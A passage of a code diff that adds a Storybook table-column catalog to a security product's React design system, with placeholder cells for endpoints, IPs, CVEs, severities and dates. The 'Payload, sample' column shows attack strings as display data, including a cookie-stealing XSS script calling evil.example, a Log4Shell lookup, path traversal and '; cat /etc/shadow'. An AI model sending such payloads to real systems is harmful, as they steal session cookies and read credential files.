@@ -1,11 +1,32 @@
+import type { ReactNode } from 'react';
 import type { Meta, StoryFn } from 'storybook-react-rsbuild';
-import { Avatar, AvatarContent, AvatarFallback, AvatarName } from '../../components/Avatar';
+import {
+  Avatar,
+  AvatarContent,
+  AvatarDescription,
+  AvatarFallback,
+  AvatarName,
+} from '../../components/Avatar';
 import { Badge } from '../../components/Badge';
+import { Button } from '../../components/Button';
+import { Code } from '../../components/Code';
 import { InlineCodeSnippet } from '../../components/CodeSnippet';
+import { Country, CountryFlag, CountryName } from '../../components/Country';
+import {
+  DropdownMenu,
+  DropdownMenuContent,
+  DropdownMenuItem,
+  DropdownMenuItemText,
+  DropdownMenuTrigger,
+} from '../../components/DropdownMenu';
 import { FormatDateTime } from '../../components/FormatDateTime';
+import { FormatDuration } from '../../components/FormatDuration';
 import { FormatNumber } from '../../components/FormatNumber';
-import { Ip, IpAddress, IpCountry } from '../../components/Ip';
+import { HttpMethod } from '../../components/HttpMethod';
+import { Ip, IpAddress, IpCountry, IpPort, IpProvider } from '../../components/Ip';
 import { Link } from '../../components/Link';
+import { MetricSparkline } from '../../components/Metric';
+import { NumericBadge } from '../../components/NumericBadge';
 import { OverflowList } from '../../components/OverflowList';
 import {
   OverflowTooltip,
@@ -13,10 +34,26 @@ import {
   OverflowTooltipTrigger,
 } from '../../components/OverflowTooltip';
 import { Page, PageContent } from '../../components/Page';
+import { ParameterPath } from '../../components/ParameterPath';
+import { ResponseCode } from '../../components/ResponseCode';
+import { HStack, VStack } from '../../components/Stack';
+import { Switch, SwitchControl } from '../../components/Switch';
 import type { TableCellContext, TableColumnDef } from '../../components/Table';
 import { Table } from '../../components/Table';
 import { Tag } from '../../components/Tag';
 import { Text } from '../../components/Text';
+import {
+  ArrowDown,
+  ArrowUp,
+  Bug,
+  Ellipsis,
+  Github,
+  Google,
+  Lock,
+  Microsoft,
+  Slack,
+  TriangleAlert,
+} from '../../icons';
 
 type AttackStatus = 'blocked' | 'monitored';
 type Severity = 'critical' | 'high' | 'medium' | 'low';
@@ -402,7 +439,7 @@ export const EmptyValues: StoryFn = () => {
 
   const renderOwner = ({ row }: TableCellContext<Credential, unknown>) =>
     row.original.owner ? (
-      <Avatar size='sm'>
+      <Avatar size='md'>
         <AvatarFallback name={row.original.owner} />
         <AvatarContent>
           <AvatarName>{row.original.owner}</AvatarName>
@@ -483,6 +520,1827 @@ export const EmptyValues: StoryFn = () => {
           getRowId={getId}
           stretch={false}
           data-testid='credentials-table'
+        />
+      </PageContent>
+    </Page>
+  );
+};
+
+type Growth = 'fixed' | 'content' | 'grow';
+
+interface CatalogColumn {
+  id: string;
+  /** The attribute, as the catalog names it. */
+  name: string;
+  /** The component that draws the cell. */
+  component: string;
+  /** min, recommended, max. */
+  width: [number, number, number];
+  growth: Growth;
+  align?: 'right';
+  /** Typical, long, several values, no value, then three more values. */
+  cells: ReactNode[];
+}
+
+interface CatalogRow {
+  id: string;
+  label: string;
+  /** Index in `CatalogColumn.cells`; -1 is the row that names the component. */
+  at: number;
+}
+
+const CATALOG_ROWS: CatalogRow[] = [
+  { id: 'component', label: 'Component', at: -1 },
+  { id: 'typical', label: 'Typical', at: 0 },
+  { id: 'long', label: 'Long', at: 1 },
+  { id: 'several', label: 'Several values', at: 2 },
+  { id: 'empty', label: 'No value', at: 3 },
+  { id: 'more-1', label: 'Another value', at: 4 },
+  { id: 'more-2', label: 'Another value', at: 5 },
+  { id: 'more-3', label: 'Another value', at: 6 },
+];
+
+/** No value and not applicable: one em dash in secondary text. */
+const EMPTY = (
+  <Text size='sm' color='secondary'>
+    —
+  </Text>
+);
+/** The attribute never holds several values. */
+const SINGLE = (
+  <Text size='xs' color='secondary' truncate>
+    One value
+  </Text>
+);
+/** The attribute is never empty. */
+const ALWAYS = (
+  <Text size='xs' color='secondary' truncate>
+    Always set
+  </Text>
+);
+
+/** The seven cells of a column, in the order of the rows. */
+const values = (...cells: ReactNode[]) => cells;
+
+const text = (value: string) => (
+  <Text size='sm' truncate>
+    {value}
+  </Text>
+);
+
+const muted = (word: string) => (
+  <Text size='sm' color='secondary'>
+    {word}
+  </Text>
+);
+
+const name = (text: string, line?: string) => (
+  <VStack gap={0} align='stretch'>
+    <OverflowTooltip>
+      <OverflowTooltipTrigger asChild>
+        <Link type='table' size='md' href='#object' className='block truncate'>
+          {text}
+        </Link>
+      </OverflowTooltipTrigger>
+      <OverflowTooltipContent>{text}</OverflowTooltipContent>
+    </OverflowTooltip>
+    {line && (
+      <Text size='xs' color='secondary' truncate>
+        {line}
+      </Text>
+    )}
+  </VStack>
+);
+
+const endpoint = (method: string, path: string, host?: string) => (
+  <VStack gap={0} align='stretch'>
+    <HStack gap={8}>
+      <HttpMethod method={method} />
+      <Link type='table' size='md' href='#endpoint' className='block truncate'>
+        {path}
+      </Link>
+    </HStack>
+    {host && (
+      <Text size='xs' color='secondary' truncate>
+        {host}
+      </Text>
+    )}
+  </VStack>
+);
+
+const person = (fullName: string) => (
+  <Avatar size='md'>
+    <AvatarFallback name={fullName} />
+    <AvatarContent>
+      <AvatarName>{fullName}</AvatarName>
+    </AvatarContent>
+  </Avatar>
+);
+
+const service = (
+  title: string,
+  line: string | undefined,
+  icon?: typeof Slack,
+  size: 'sm' | 'md' = 'md',
+) => (
+  <Avatar size={size}>
+    {icon ? <AvatarFallback icon={icon} /> : <AvatarFallback name={title} />}
+    <AvatarContent>
+      <AvatarName>{title}</AvatarName>
+      {line && <AvatarDescription>{line}</AvatarDescription>}
+    </AvatarContent>
+  </Avatar>
+);
+
+const snippet = (value: string, copyable = true) => (
+  <InlineCodeSnippet
+    code={value}
+    size='sm'
+    copyable={copyable}
+    className='block max-w-full truncate'
+  />
+);
+
+const renderTag = (label: string) => <Tag key={label}>{label}</Tag>;
+const tags = (...labels: string[]) => (
+  <OverflowList className='gap-4' items={labels} itemRenderer={renderTag} />
+);
+
+const renderCve = (cve: string) => (
+  <Tag key={cve}>
+    <Bug />
+    {cve}
+  </Tag>
+);
+const cves = (...ids: string[]) => (
+  <OverflowList className='gap-4' items={ids} itemRenderer={renderCve} />
+);
+
+const renderCounted = ([label, count]: [string, number]) => (
+  <Tag key={label}>
+    {label}
+    <span className='text-text-secondary'>· {count}</span>
+  </Tag>
+);
+const counted = (...items: [string, number][]) => (
+  <OverflowList className='gap-4' items={items} itemRenderer={renderCounted} />
+);
+
+const renderAddress = (address: string) => (
+  <Ip key={address}>
+    <IpCountry code='US' />
+    <IpAddress>{address}</IpAddress>
+  </Ip>
+);
+
+const renderHost = (host: string) => (
+  <Code key={host} size='m'>
+    {host}
+  </Code>
+);
+
+const renderCountry = (code: 'NL' | 'DE' | 'BR' | 'JP' | 'AE') => (
+  <Country key={code} code={code}>
+    <CountryFlag />
+    <CountryName />
+  </Country>
+);
+
+const code = (value: string) => (
+  <Code size='m' truncate>
+    {value}
+  </Code>
+);
+
+type StatusColor = 'green' | 'gray' | 'yellow' | 'blue' | 'red';
+
+const status = (label: string, color: StatusColor) => (
+  <Badge variant='dotted' type='secondary' color={color}>
+    {label}
+  </Badge>
+);
+
+/** A status that asks a person to act: the icon takes the place of the dot. */
+const attention = (label: string, color: StatusColor = 'yellow') => (
+  <Badge type='secondary' color={color}>
+    <TriangleAlert />
+    {label}
+  </Badge>
+);
+
+const severity = (label: string, color: 'red' | 'w-orange' | 'yellow' | 'slate') => (
+  <Badge color={color}>{label}</Badge>
+);
+
+const risk = (label: string, color: 'red' | 'w-orange' | 'yellow' | 'slate', score: string) => (
+  <HStack gap={8}>
+    <Badge color={color}>{label}</Badge>
+    <Text size='sm'>{score}</Text>
+  </HStack>
+);
+
+const scope = (label: string, color: 'violet' | 'blue', inherited = false) => (
+  <HStack gap={4}>
+    {inherited && <Lock size='sm' className='text-icon-secondary' />}
+    <Badge variant='dotted' type='text' color={color}>
+      {label}
+    </Badge>
+  </HStack>
+);
+
+const listType = (label: string, color: 'red' | 'green') => (
+  <Badge variant='dotted' type='text' color={color}>
+    {label}
+  </Badge>
+);
+
+const summary = (kind: string, details: string) => (
+  <Text size='sm' truncate>
+    {kind} <span className='text-text-secondary'>· {details}</span>
+  </Text>
+);
+
+const condition = (field: string, operator: string, value: string) => (
+  <Text size='sm' truncate>
+    {field} <span className='text-text-secondary'>{operator}</span> {value}
+  </Text>
+);
+
+const partOfWhole = (part: number, whole: number) => (
+  <Text size='sm'>
+    <FormatNumber value={part} notation='standard' typography='inherit' /> /{' '}
+    <FormatNumber value={whole} notation='standard' typography='inherit' />
+  </Text>
+);
+
+const captioned = (value: string, caption: string) => (
+  <VStack gap={0} align='stretch'>
+    <Text size='sm'>{value}</Text>
+    <Text size='xs' color='secondary' truncate>
+      {caption}
+    </Text>
+  </VStack>
+);
+
+const delta = (label: string, direction: 'up' | 'down' | 'flat') => (
+  <Badge
+    type='text-color'
+    color={direction === 'up' ? 'red' : direction === 'down' ? 'green' : 'slate'}
+  >
+    {direction === 'up' && <ArrowUp />}
+    {direction === 'down' && <ArrowDown />}
+    {label}
+  </Badge>
+);
+
+const trend = (values: number[], color: 'neutral' | 'negative' = 'neutral') => (
+  <MetricSparkline
+    className='h-24 w-full'
+    color={color}
+    data={values.map((value, day) => ({ x: `Day ${day + 1}`, value }))}
+  />
+);
+
+const rowButton = (label: string) => (
+  <Button variant='outline' color='neutral' size='small'>
+    {label}
+  </Button>
+);
+
+const toggle = (on: boolean) => (
+  <Switch defaultChecked={on} aria-label='Enabled'>
+    <SwitchControl />
+  </Switch>
+);
+
+const CATALOG: CatalogColumn[] = [
+  // Master cell
+  {
+    id: 'name',
+    name: 'Object name',
+    component: "Link type='table'",
+    width: [220, 320, 480],
+    growth: 'grow',
+    cells: values(
+      name('SQL injection in /orders'),
+      name('Server-side request forgery through the image import endpoint of the partner portal'),
+      SINGLE,
+      ALWAYS,
+      name('Checkout API', 'dep_8f2a91c41'),
+      name('Log requests', 'Lua · Organization'),
+      name('Nightly scan', 'Daily · 02:00 UTC'),
+    ),
+  },
+  {
+    id: 'endpoint',
+    name: 'Endpoint',
+    component: 'HttpMethod + Link',
+    width: [260, 360, 540],
+    growth: 'grow',
+    cells: values(
+      endpoint('GET', '/api/v2/orders/{id}'),
+      endpoint('POST', '/api/v2/customers/{customerId}/payment-methods/{methodId}/verify'),
+      SINGLE,
+      ALWAYS,
+      endpoint('GET', '/api/v2/orders/{id}', 'shop.example.com'),
+      endpoint('PUT', '/cart', 'shop.example.com'),
+      endpoint('DELETE', '/users/{id}', 'admin.example.com'),
+    ),
+  },
+  {
+    id: 'user',
+    name: 'Person',
+    component: "Avatar size='md'",
+    width: [200, 280, 420],
+    growth: 'grow',
+    cells: values(
+      person('Anna Miller'),
+      person('Maximilian Alexander von Hohenberg-Schwarzenfeld'),
+      SINGLE,
+      ALWAYS,
+      person('Dev Patel'),
+      person('Sara Lind'),
+      person('Omar Haddad'),
+    ),
+  },
+  {
+    id: 'integration',
+    name: 'Integration, channel',
+    component: 'Avatar + AvatarDescription',
+    width: [220, 300, 440],
+    growth: 'grow',
+    cells: values(
+      service('Security alerts', 'Slack · #sec-alerts', Slack),
+      service(
+        'Production incidents of the payments gateway in the EU region',
+        'Slack · #payments-gateway-eu-production-incidents',
+        Slack,
+      ),
+      SINGLE,
+      ALWAYS,
+      service('Google UXD staff', 'Google Workspace', Google),
+      service('New UXD', 'Microsoft Entra ID', Microsoft),
+      service('Release notes', 'GitHub · wallarm/design-system', Github),
+    ),
+  },
+  {
+    id: 'order',
+    name: 'Order number',
+    component: "Text color='secondary'",
+    width: [64, 64, 64],
+    growth: 'fixed',
+    cells: values(muted('1'), muted('128'), SINGLE, ALWAYS, muted('2'), muted('3'), muted('4')),
+  },
+  // People
+  {
+    id: 'email',
+    name: 'Email',
+    component: 'Text',
+    width: [180, 240, 320],
+    growth: 'content',
+    cells: values(
+      text('anna.miller@example.com'),
+      text('maximilian.von.hohenberg@subsidiary.example-holding.com'),
+      SINGLE,
+      EMPTY,
+      text('dev@example.com'),
+      text('sara.lind@example.com'),
+      text('ci@example.com'),
+    ),
+  },
+  {
+    id: 'actor',
+    name: 'Created by, actor',
+    component: "Avatar size='md'",
+    width: [140, 180, 240],
+    growth: 'content',
+    cells: values(
+      person('Anna Miller'),
+      person('Maximilian von Hohenberg'),
+      SINGLE,
+      EMPTY,
+      person('Dev Patel'),
+      person('Sara Lind'),
+      muted('System'),
+    ),
+  },
+  {
+    id: 'roles',
+    name: 'Roles',
+    component: 'OverflowList of Tag',
+    width: [200, 256, 340],
+    growth: 'content',
+    cells: values(
+      tags('Admin'),
+      tags('Read-only security analyst'),
+      tags('Admin', 'Analyst', 'Deploy', 'Billing', 'Viewer'),
+      EMPTY,
+      tags('Analyst'),
+      tags('Deploy', 'Billing'),
+      tags('Global admin'),
+    ),
+  },
+  {
+    id: 'groups',
+    name: 'Groups',
+    component: 'OverflowList of Tag',
+    width: [200, 256, 340],
+    growth: 'content',
+    cells: values(
+      tags('Security team'),
+      tags('Platform reliability engineering'),
+      tags('Security team', 'SRE', 'Support', 'EU', 'Contractors', 'Everyone', 'On-call'),
+      EMPTY,
+      tags('Contractors'),
+      tags('Support', 'EU'),
+      tags('Everyone'),
+    ),
+  },
+  {
+    id: 'provider',
+    name: 'Provider, service',
+    component: "Avatar size='sm'",
+    width: [140, 180, 240],
+    growth: 'content',
+    cells: values(
+      service('Slack', undefined, Slack, 'sm'),
+      service('Microsoft Entra ID', undefined, Microsoft, 'sm'),
+      SINGLE,
+      EMPTY,
+      service('Google', undefined, Google, 'sm'),
+      service('GitHub', undefined, Github, 'sm'),
+      text('Password'),
+    ),
+  },
+  // Network
+  {
+    id: 'ip',
+    name: 'IP address',
+    component: 'Ip + IpCountry + IpAddress',
+    width: [120, 168, 220],
+    growth: 'content',
+    cells: values(
+      <Ip>
+        <IpCountry code='US' />
+        <IpAddress>203.0.113.7</IpAddress>
+      </Ip>,
+      <Ip>
+        <IpCountry code='JP' />
+        <IpAddress>2001:db8:85a3::8a2e:370:7334</IpAddress>
+      </Ip>,
+      <OverflowList
+        className='gap-8'
+        items={['203.0.113.7', '198.51.100.24', '192.0.2.55', '203.0.113.201']}
+        itemRenderer={renderAddress}
+      />,
+      EMPTY,
+      <Ip>
+        <IpCountry code='DE' />
+        <IpAddress>198.51.100.24</IpAddress>
+      </Ip>,
+      <Ip>
+        <IpAddress>10.0.4.12</IpAddress>
+      </Ip>,
+      <Ip>
+        <IpAddress>198.51.100.0/24</IpAddress>
+      </Ip>,
+    ),
+  },
+  {
+    id: 'ip-provider',
+    name: 'IP with provider',
+    component: 'Ip + IpProvider',
+    width: [160, 220, 300],
+    growth: 'content',
+    cells: values(
+      <Ip>
+        <IpCountry code='US' />
+        <IpAddress>203.0.113.7</IpAddress>
+        <IpProvider>AWS</IpProvider>
+      </Ip>,
+      <Ip>
+        <IpCountry code='JP' />
+        <IpAddress>2001:db8:85a3::8a2e:370:7334</IpAddress>
+        <IpProvider>Azure</IpProvider>
+      </Ip>,
+      SINGLE,
+      EMPTY,
+      <Ip>
+        <IpCountry code='DE' />
+        <IpAddress>198.51.100.24</IpAddress>
+        <IpProvider>GCP</IpProvider>
+      </Ip>,
+      <Ip>
+        <IpCountry code='NL' />
+        <IpAddress>192.0.2.55</IpAddress>
+        <IpProvider>VPN</IpProvider>
+      </Ip>,
+      <Ip>
+        <IpCountry code='BR' />
+        <IpAddress>203.0.113.201</IpAddress>
+        <IpProvider>Tor</IpProvider>
+      </Ip>,
+    ),
+  },
+  {
+    id: 'ip-port',
+    name: 'IP with port',
+    component: 'Ip + IpPort',
+    width: [150, 200, 270],
+    growth: 'content',
+    cells: values(
+      <Ip>
+        <IpCountry code='US' />
+        <IpAddress>203.0.113.7</IpAddress>
+        <IpPort>:443</IpPort>
+      </Ip>,
+      <Ip>
+        <IpCountry code='JP' />
+        <IpAddress>2001:db8::7334</IpAddress>
+        <IpPort>:8443</IpPort>
+      </Ip>,
+      SINGLE,
+      EMPTY,
+      <Ip>
+        <IpCountry code='DE' />
+        <IpAddress>198.51.100.24</IpAddress>
+        <IpPort>:80</IpPort>
+      </Ip>,
+      <Ip>
+        <IpAddress>10.0.4.12</IpAddress>
+        <IpPort>:5432</IpPort>
+      </Ip>,
+      <Ip>
+        <IpCountry code='NL' />
+        <IpAddress>192.0.2.55</IpAddress>
+        <IpPort>:22</IpPort>
+      </Ip>,
+    ),
+  },
+  {
+    id: 'host',
+    name: 'Host, domain',
+    component: "Code size='m'",
+    width: [160, 240, 320],
+    growth: 'content',
+    cells: values(
+      code('api.example.com'),
+      code('payments-gateway.checkout.eu-west-1.internal.example.com'),
+      <OverflowList
+        className='gap-8'
+        items={['api.example.com', 'shop.example.com', 'admin.example.com', 'cdn.example.com']}
+        itemRenderer={renderHost}
+      />,
+      EMPTY,
+      code('shop.example.com'),
+      code('localhost:8080'),
+      code('*.example.com'),
+    ),
+  },
+  {
+    id: 'path',
+    name: 'Path, URI',
+    component: "Code size='m'",
+    width: [200, 280, 380],
+    growth: 'content',
+    cells: values(
+      code('/api/v2/orders/8812'),
+      code('/api/v2/customers/5521/payment-methods/9917/verify?source=mobile'),
+      SINGLE,
+      EMPTY,
+      code('/'),
+      code('/login'),
+      code('/graphql'),
+    ),
+  },
+  {
+    id: 'method',
+    name: 'HTTP method',
+    component: 'HttpMethod',
+    width: [96, 96, 96],
+    growth: 'fixed',
+    cells: values(
+      <HttpMethod method='GET' />,
+      <HttpMethod method='OPTIONS' />,
+      SINGLE,
+      EMPTY,
+      <HttpMethod method='POST' />,
+      <HttpMethod method='PUT' />,
+      <HttpMethod method='DELETE' />,
+    ),
+  },
+  {
+    id: 'response-code',
+    name: 'Response code',
+    component: 'ResponseCode',
+    width: [96, 96, 96],
+    growth: 'fixed',
+    cells: values(
+      <ResponseCode code={200} />,
+      <ResponseCode code={204} />,
+      SINGLE,
+      EMPTY,
+      <ResponseCode code={301} />,
+      <ResponseCode code={404} />,
+      <ResponseCode code={500} />,
+    ),
+  },
+  {
+    id: 'protocol',
+    name: 'Protocol',
+    component: 'Tag',
+    width: [96, 96, 96],
+    growth: 'fixed',
+    cells: values(
+      <Tag>REST</Tag>,
+      <Tag>GraphQL</Tag>,
+      SINGLE,
+      EMPTY,
+      <Tag>gRPC</Tag>,
+      <Tag>MCP</Tag>,
+      <Tag>SOAP</Tag>,
+    ),
+  },
+  {
+    id: 'parameter',
+    name: 'Request parameter',
+    component: 'ParameterPath',
+    width: [180, 240, 320],
+    growth: 'content',
+    cells: values(
+      <ParameterPath method='POST' segments={['body', 'email']} />,
+      <ParameterPath method='POST' segments={['body', 'user', 'addresses', '0', 'street']} />,
+      SINGLE,
+      EMPTY,
+      <ParameterPath method='GET' segments={['query', 'id']} />,
+      <ParameterPath segments={['header', 'Cookie']} />,
+      <ParameterPath segments={['path', '2']} />,
+    ),
+  },
+  {
+    id: 'payload',
+    name: 'Payload, sample',
+    component: 'InlineCodeSnippet',
+    width: [200, 280, 380],
+    growth: 'content',
+    cells: values(
+      snippet("' OR 1=1 --"),
+      snippet('<script>fetch("https://evil.example/c?"+document.cookie)</script>'),
+      SINGLE,
+      EMPTY,
+      snippet('../../etc/passwd'),
+      snippet('${jndi:ldap://x}'),
+      snippet('; cat /etc/shadow'),
+    ),
+  },
+  {
+    id: 'user-agent',
+    name: 'User agent',
+    component: "Code size='m'",
+    width: [180, 240, 320],
+    growth: 'content',
+    cells: values(
+      code('curl/8.4.0'),
+      code('Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15'),
+      SINGLE,
+      EMPTY,
+      code('python-requests/2.31'),
+      code('sqlmap/1.7'),
+      code('Go-http-client/2.0'),
+    ),
+  },
+  {
+    id: 'authentication',
+    name: 'Authentication',
+    component: 'Tag',
+    width: [100, 140, 180],
+    growth: 'content',
+    cells: values(
+      tags('Bearer'),
+      tags('OAuth 2.0'),
+      tags('Bearer', 'API key', 'Basic'),
+      muted('None'),
+      tags('API key'),
+      tags('Basic'),
+      tags('mTLS'),
+    ),
+  },
+  {
+    id: 'country',
+    name: 'Country',
+    component: 'Country',
+    width: [120, 160, 220],
+    growth: 'content',
+    cells: values(
+      renderCountry('NL'),
+      renderCountry('AE'),
+      <OverflowList
+        className='gap-8'
+        items={['NL', 'DE', 'BR', 'JP'] as const}
+        itemRenderer={renderCountry}
+      />,
+      EMPTY,
+      renderCountry('DE'),
+      renderCountry('BR'),
+      renderCountry('JP'),
+    ),
+  },
+  // Identifiers
+  {
+    id: 'id',
+    name: 'ID',
+    component: 'InlineCodeSnippet',
+    width: [140, 200, 280],
+    growth: 'content',
+    cells: values(
+      snippet('log-demo'),
+      snippet('4bc509c6-a7f7-4f4e-800a-2f61c0d1e9b7'),
+      SINGLE,
+      EMPTY,
+      snippet('acl_77b0e2'),
+      snippet('dep_8f2a91c41'),
+      snippet('rule-42'),
+    ),
+  },
+  {
+    id: 'code-value',
+    name: 'Code value',
+    component: 'InlineCodeSnippet copyable={false}',
+    width: [130, 180, 240],
+    growth: 'content',
+    cells: values(
+      snippet('application/json', false),
+      snippet('Content-Security-Policy-Report-Only', false),
+      SINGLE,
+      EMPTY,
+      snippet('eu-west-1', false),
+      snippet('v2', false),
+      snippet('true', false),
+    ),
+  },
+  {
+    id: 'secret',
+    name: 'Secret, token',
+    component: "Code size='m'",
+    width: [140, 180, 240],
+    growth: 'content',
+    cells: values(
+      code('wlrm_••••4f2a'),
+      code('wlrm_live_••••••••9Q4K'),
+      SINGLE,
+      EMPTY,
+      code('sk-••••TyTs'),
+      code('••••••••'),
+      code('pk_••••h3uR'),
+    ),
+  },
+  {
+    id: 'cve',
+    name: 'CVE',
+    component: 'Tag + Bug',
+    width: [130, 170, 230],
+    growth: 'content',
+    cells: values(
+      cves('CVE-2024-3094'),
+      cves('CVE-2021-44228'),
+      cves('CVE-2024-3094', 'CVE-2023-4863', 'CVE-2014-0160'),
+      EMPTY,
+      cves('CVE-2023-4863'),
+      cves('CVE-2014-0160'),
+      cves('CVE-2017-5638'),
+    ),
+  },
+  {
+    id: 'cwe',
+    name: 'CWE, OWASP',
+    component: 'Tag',
+    width: [120, 160, 220],
+    growth: 'content',
+    cells: values(
+      tags('CWE-89'),
+      tags('CWE-1321'),
+      tags('CWE-89', 'CWE-79', 'CWE-22', 'CWE-352'),
+      EMPTY,
+      tags('API1:2023'),
+      tags('A03:2021'),
+      tags('CWE-79'),
+    ),
+  },
+  {
+    id: 'ticket',
+    name: 'Ticket',
+    component: 'Link',
+    width: [100, 140, 190],
+    growth: 'content',
+    cells: values(
+      <Link size='md' href='#ticket' className='block truncate'>
+        WDS-212
+      </Link>,
+      <Link size='md' href='#ticket' className='block truncate'>
+        PLATFORM-10482
+      </Link>,
+      SINGLE,
+      EMPTY,
+      <Link size='md' href='#ticket' className='block truncate'>
+        INC-12
+      </Link>,
+      <Link size='md' href='#ticket' className='block truncate'>
+        SEC-7
+      </Link>,
+      <Link size='md' href='#ticket' className='block truncate'>
+        DESIGN-340
+      </Link>,
+    ),
+  },
+  {
+    id: 'version',
+    name: 'Version',
+    component: "Code size='m'",
+    width: [96, 96, 130],
+    growth: 'content',
+    cells: values(
+      code('5.5.0'),
+      code('6.0.0-rc.12'),
+      SINGLE,
+      EMPTY,
+      code('4.10.2'),
+      code('latest'),
+      code('0.9'),
+    ),
+  },
+  // Classification
+  {
+    id: 'status',
+    name: 'Status',
+    component: "Badge variant='dotted' type='secondary'",
+    width: [140, 140, 140],
+    growth: 'fixed',
+    cells: values(
+      status('Blocked', 'red'),
+      attention('Needs attention'),
+      SINGLE,
+      ALWAYS,
+      status('Active', 'green'),
+      status('In progress', 'blue'),
+      status('Deactivated', 'gray'),
+    ),
+  },
+  {
+    id: 'severity',
+    name: 'Severity, risk',
+    component: 'Badge',
+    width: [110, 110, 110],
+    growth: 'fixed',
+    cells: values(
+      severity('High', 'w-orange'),
+      severity('Critical', 'red'),
+      SINGLE,
+      EMPTY,
+      severity('Critical', 'red'),
+      severity('Medium', 'yellow'),
+      severity('Low', 'slate'),
+    ),
+  },
+  {
+    id: 'risk-score',
+    name: 'Risk score',
+    component: 'Badge + Text',
+    width: [130, 130, 130],
+    growth: 'fixed',
+    cells: values(
+      risk('High', 'w-orange', '7.5'),
+      risk('Critical', 'red', '10.0'),
+      SINGLE,
+      EMPTY,
+      risk('Critical', 'red', '9.8'),
+      risk('Medium', 'yellow', '5.0'),
+      risk('Low', 'slate', '1.0'),
+    ),
+  },
+  {
+    id: 'attack-type',
+    name: 'Attack type, category',
+    component: 'OverflowList of Tag',
+    width: [130, 180, 240],
+    growth: 'content',
+    cells: values(
+      tags('SQLi'),
+      tags('Server-side template injection'),
+      tags('SQLi', 'XSS', 'RCE', 'Path traversal'),
+      EMPTY,
+      tags('Path traversal'),
+      tags('Brute force'),
+      tags('BOLA'),
+    ),
+  },
+  {
+    id: 'list-type',
+    name: 'List type',
+    component: "Badge variant='dotted' type='text'",
+    width: [120, 120, 120],
+    growth: 'fixed',
+    cells: values(
+      listType('Block list', 'red'),
+      listType('Allow list', 'green'),
+      SINGLE,
+      ALWAYS,
+      listType('Block list', 'red'),
+      listType('Allow list', 'green'),
+      listType('Block list', 'red'),
+    ),
+  },
+  {
+    id: 'scope',
+    name: 'Scope',
+    component: "Badge variant='dotted' type='text'",
+    width: [120, 150, 200],
+    growth: 'content',
+    cells: values(
+      scope('Organization', 'violet'),
+      scope('payments-gateway-eu-west-1', 'blue'),
+      SINGLE,
+      EMPTY,
+      scope('checkout-prod', 'blue'),
+      scope('Organization', 'violet', true),
+      scope('Global', 'violet'),
+    ),
+  },
+  {
+    id: 'type',
+    name: 'Type (plain)',
+    component: 'Text',
+    width: [80, 120, 160],
+    growth: 'content',
+    cells: values(
+      text('Lua'),
+      text('WAAP Connector'),
+      SINGLE,
+      EMPTY,
+      text('Inline WAAP'),
+      text('Splunk HEC'),
+      text('Webhook'),
+    ),
+  },
+  {
+    id: 'role-type',
+    name: 'Role type',
+    component: "Badge type='secondary'",
+    width: [120, 120, 120],
+    growth: 'fixed',
+    cells: values(
+      <Badge type='secondary' color='slate'>
+        Predefined
+      </Badge>,
+      <Badge type='secondary' color='slate'>
+        Predefined
+      </Badge>,
+      SINGLE,
+      ALWAYS,
+      <Badge type='secondary' color='slate'>
+        Managed
+      </Badge>,
+      <Badge type='secondary' color='violet'>
+        Custom
+      </Badge>,
+      <Badge type='secondary' color='violet'>
+        Custom
+      </Badge>,
+    ),
+  },
+  {
+    id: 'source',
+    name: 'Owner, source',
+    component: 'Text',
+    width: [100, 140, 180],
+    growth: 'content',
+    cells: values(
+      text('Wallarm managed'),
+      text('Passive Detection'),
+      SINGLE,
+      EMPTY,
+      text('Custom'),
+      text('Predefined'),
+      text('Active scan'),
+    ),
+  },
+  {
+    id: 'summary',
+    name: 'Composition summary',
+    component: 'Text, details in secondary',
+    width: [160, 220, 300],
+    growth: 'content',
+    cells: values(
+      summary('Mixed', '1 IP range, 1 IP list'),
+      summary('Mixed', '12 IP ranges, 3 IP lists, 2 countries'),
+      SINGLE,
+      EMPTY,
+      summary('IP', '4 IP ranges'),
+      summary('Deployments', '7'),
+      summary('Group', 'Infrastructure Admins'),
+    ),
+  },
+  {
+    id: 'sensitive-data',
+    name: 'Sensitive data',
+    component: 'OverflowList of Tag',
+    width: [140, 180, 240],
+    growth: 'content',
+    cells: values(
+      tags('Email'),
+      tags('Payment card number'),
+      tags('Email', 'Phone', 'Token', 'SSN', 'Password', 'Address'),
+      EMPTY,
+      tags('Token'),
+      tags('SSN'),
+      tags('Password'),
+    ),
+  },
+  {
+    id: 'tags',
+    name: 'Tags, labels',
+    component: 'OverflowList of Tag',
+    width: [200, 256, 340],
+    growth: 'content',
+    cells: values(
+      tags('production'),
+      tags('customer-facing-payment-services'),
+      tags('production', 'eu', 'pci', 'tier-1', 'legacy'),
+      EMPTY,
+      tags('staging'),
+      tags('internal', 'eu'),
+      tags('deprecated'),
+    ),
+  },
+  {
+    id: 'tag-count',
+    name: 'Tag with a count',
+    component: 'Tag, count in secondary',
+    width: [200, 260, 350],
+    growth: 'content',
+    cells: values(
+      counted(['Core authentication', 4]),
+      counted(['Infrastructure discovery', 128]),
+      counted(['Core authentication', 4], ['Discovery', 2], ['Billing', 9], ['Attacks', 1]),
+      EMPTY,
+      counted(['API Sessions', 10]),
+      counted(['Attacks', 1]),
+      counted(['Billing', 0]),
+    ),
+  },
+  // Time
+  {
+    id: 'recency',
+    name: 'Recency',
+    component: 'FormatDateTime',
+    width: [110, 140, 180],
+    growth: 'content',
+    cells: values(
+      <FormatDateTime value='2026-12-14T08:31:00' />,
+      <FormatDateTime value='2026-11-22T10:00:00' />,
+      SINGLE,
+      muted('Never'),
+      <FormatDateTime value='2026-12-14T10:26:00' />,
+      <FormatDateTime value='2026-12-13T18:02:00' />,
+      <FormatDateTime value='2025-09-30T23:59:00' />,
+    ),
+  },
+  {
+    id: 'moment',
+    name: 'Exact moment',
+    component: "FormatDateTime format='datetime' layout='inline'",
+    width: [180, 220, 280],
+    growth: 'content',
+    cells: values(
+      <FormatDateTime value='2026-12-14T10:31:39' format='datetime' layout='inline' />,
+      <FormatDateTime value='2025-09-30T23:59:59' format='datetime' layout='inline' />,
+      SINGLE,
+      ALWAYS,
+      <FormatDateTime value='2026-12-14T09:58:02' format='datetime' layout='inline' />,
+      <FormatDateTime value='2026-12-13T18:02:11' format='datetime' layout='inline' />,
+      <FormatDateTime value='2026-01-02T00:00:00' format='datetime' layout='inline' />,
+    ),
+  },
+  {
+    id: 'day',
+    name: 'Day',
+    component: "FormatDateTime format='date'",
+    width: [110, 140, 180],
+    growth: 'content',
+    cells: values(
